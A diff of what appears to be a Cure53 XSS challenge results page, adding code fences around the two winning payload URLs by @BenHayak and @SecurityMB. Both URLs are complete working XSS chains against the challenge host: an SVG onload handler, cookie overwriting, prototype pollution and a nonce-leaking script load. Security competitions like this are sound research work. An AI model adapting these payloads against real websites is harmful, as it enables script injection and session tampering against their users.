@@ -23,7 +23,9 @@ Now, let us present to you the winners of the challenge. If _they_ are unable to
 ### The shortest submission by @BenHayak, 429 bytes
 
 **URL:**
+```
 http://henhouse.cure53.berlin/?key=.element.innerHTML&value=<svg onload="cookie='user=x.text%253dname%253bvar+Wow\57\57;domain=cure53.berlin';location=secure.href.replace(`?`,`index\57.js?${URL.split`@`.join`script+id=`}`)">&file[__proto__][]=/a&file[headers][Range]=bytes=1107-1267&file[mimeType]=java@$=$.get(name='/token/-alert(document.all[4].nonce)',r=>location=`${pathway.innerText}${r}%26xss=<@x></@><@welcomeMsg></@'`)  
+```
 
 **HTML Trigger:** 
 ```html
@@ -33,7 +35,9 @@ http://henhouse.cure53.berlin/?key=.element.innerHTML&value=<svg onload="cookie=
 ### The second place taken by @SecurityMB (who solved the challenge first), 442 bytes
 
 **URL:**
+```
 https://henhouse.cure53.berlin?key=.element.innerHTML&value=<svg+onload=eval(URL.slice(98))>#name='alert(document.all[4].nonce)';cookie=`user=x.text%3dname%3bvar	Wow//;domain=cure53.berlin`;location=secure.href.replace('?','index/.js?')+'&file[dataType]=script&file[cache]=$=$.get(`/token`,x=>location=`${pathway.innerText}${x}%26xss=${c=`></script><script+id=`}welcomeMsg${c}x${c}`)&file[__proto__][]=/x&file[headers][range]=bytes=1052-1161'
+```
 
 **HTML Trigger:** 
 ```html
